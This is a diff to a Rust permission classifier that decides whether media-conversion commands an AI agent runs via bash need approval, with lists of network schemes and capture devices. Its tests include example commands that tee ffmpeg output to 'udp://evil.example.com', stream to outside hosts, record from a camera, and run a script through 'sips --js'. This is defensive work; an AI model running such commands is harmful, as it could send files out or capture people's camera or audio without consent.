@@ -850,19 +850,26 @@ fn forbidden_ffmpeg_arg(a: &str) -> Option<String> {
 }
 
 /// ffmpeg formats that are a device: the camera, the microphone, the screen, the speakers, a window.
-const FFMPEG_DEVICES: &[&str] = &["avfoundation", "audiotoolbox", "sdl", "sdl2", "opengl", "decklink"];
+const FFMPEG_DEVICES: &[&str] = &["avfoundation", "audiotoolbox", "sdl", "sdl2", "opengl", "openal", "decklink"];
+/// Protocols beyond [`FFMPEG_SCHEMES`]: they need no `//` behind the colon.
+const FFMPEG_OTHER_SCHEMES: &[&str] = &["srtp:", "udplite:", "sctp:", "rist:", "rtmpe:", "rtmpt:", "rtmpte:", "rtmpts:", "gophers:", "httpproxy:", "ipfs:", "ipns:", "amqp:", "zmq:", "tee:", "concatf:", "fd:"];
+/// Programs that only convert one file into another.
+const CONVERTERS: &[&str] = &["sips", "djpeg", "cjpeg", "jpegtran", "cwebp", "dwebp", "afconvert", "afinfo"];
+
+pub(crate) fn is_converter(name: &str) -> bool {
+    CONVERTERS.contains(&name) || IM_TOOLS.contains(&name) || matches!(name, "ffmpeg" | "ffprobe" | "ffplay")
+}
 
 /// Classify a converter that an agent runs through `bash` (not through `convert_media`): `None` when the command
 /// is not one. A coder, protocol or `@file` form that reads other files or the network is **denied** (it cannot be
 /// approved from chat). Tools that turn one file of the workspace into another are development tools like `python` with
-/// a script that does the same; ImageMagick, whose files can be programs, a device, a network address and
-/// `sips --js` are asked about.
+/// a script that does the same; ImageMagick, whose files can be programs, a device, a network address, several outputs in
+/// one word (`-f tee`), a format nobody can tell and `sips --js` are asked about.
 pub(crate) fn classify_media_command(cmd: &SimpleCommand) -> Option<Class> {
     let name = cmd.name();
     match name {
         "sips" if cmd.args().iter().any(|a| a.starts_with("-j") || a.starts_with("--j")) => return Some(Class::Ask("`sips --js` runs a script".into())),
-        "sips" | "djpeg" | "cjpeg" | "jpegtran" | "cwebp" | "dwebp" | "afconvert" => return Some(Class::Dev),
-        "afinfo" => return Some(Class::ReadOnly),
+        n if CONVERTERS.contains(&n) => return Some(Class::Dev),
         _ => {}
     }
     let (kind, refusal): (&str, fn(&str) -> Option<String>) = if IM_TOOLS.contains(&name) {
@@ -878,15 +885,20 @@ pub(crate) fn classify_media_command(cmd: &SimpleCommand) -> Option<Class> {
         }
     }
     let a = cmd.args();
-    if a.iter().any(|a| a.contains("://")) {
+    if a.iter().map(|a| a.to_ascii_lowercase()).any(|a| a.contains("://") || FFMPEG_OTHER_SCHEMES.iter().any(|s| a.starts_with(s))) {
         return Some(Class::Ask(format!("network access (`{name}`)")));
     }
-    if let Some(d) = a.windows(2).find(|w| w[0] == "-f" && FFMPEG_DEVICES.contains(&w[1].as_str())) {
-        return Some(Class::Ask(format!("`{name}` uses a device (`{}`)", d[1])));
+    for (i, f) in a.iter().enumerate().skip(1).filter(|(i, _)| kind == "ffmpeg" && a[i - 1] == "-f") {
+        let why = match f.to_ascii_lowercase().as_str() {
+            _ if cmd.arg_is_dynamic(i + 1) => "a format that is only known when it runs, perhaps a device",
+            "tee" => "several outputs in one word",
+            d if FFMPEG_DEVICES.contains(&d) => "a device",
+            _ => continue,
+        };
+        return Some(Class::Ask(format!("`{name}` uses {why} (`{f}`)")));
     }
     Some(match name {
-        "ffmpeg" => Class::Dev,
-        "ffprobe" => Class::ReadOnly,
+        "ffmpeg" | "ffprobe" => Class::Dev,
         _ => Class::Ask(format!("runs `{name}` ({kind}); the convert_media tool does conversions with limits")),
     })
 }
@@ -1397,16 +1409,18 @@ mod tests {
             "ffmpeg -f avfoundation -i 1 out.mov",
             "ffmpeg -i in.wav -f audiotoolbox -",
             "ffmpeg -i in.mp4 -f tee 'a.mp4|[f=mpegts]udp://evil.example.com:1'",
+            "ffmpeg -i in.mp4 -f 'tee' '[f=mpegts]tcp:h:1|b.mp4'",
+            "ffmpeg -i in.mp4 -f mpegts srtp:h:1",
+            "ffmpeg -f \"$F\" -i 0 a.mov",
+            "ffmpeg -f AVFoundation -i 0 a.mov",
             "sips -j evil.js",
             "sips --js evil.js a.png",
         ] {
             assert!(matches!(class_of(ask), Class::Ask(_)), "{ask}: {:?}", class_of(ask));
         }
-        for dev in ["ffmpeg -i in.wav out.mp3", "ffmpeg -i x.mp4 -vf scale=100:-2 y.mp4", "sips -Z 100 a.png --out b.png", "djpeg -outfile a.ppm a.jpg", "afconvert -f WAVE a.m4a b.wav"] {
+        // Read-only mode asks about them all, as it did before they were known: `ffprobe -report` writes a file.
+        for dev in ["ffprobe -v error -show_streams a.mp4", "afinfo a.wav", "sips -g pixelWidth a.png", "ffmpeg -i in.wav out.mp3", "ffmpeg -i x.mp4 -vf scale=100:-2 y.mp4", "sips -Z 100 a.png --out b.png", "djpeg -outfile a.ppm a.jpg", "afconvert -f WAVE a.m4a b.wav"] {
             assert_eq!(class_of(dev), Class::Dev, "{dev}");
-        }
-        for read in ["ffprobe -v error -show_streams a.mp4", "afinfo a.wav"] {
-            assert_eq!(class_of(read), Class::ReadOnly, "{read}");
         }
         assert!(classify_media_command(&crate::parse::parse("ls -la")[0]).is_none());
     }
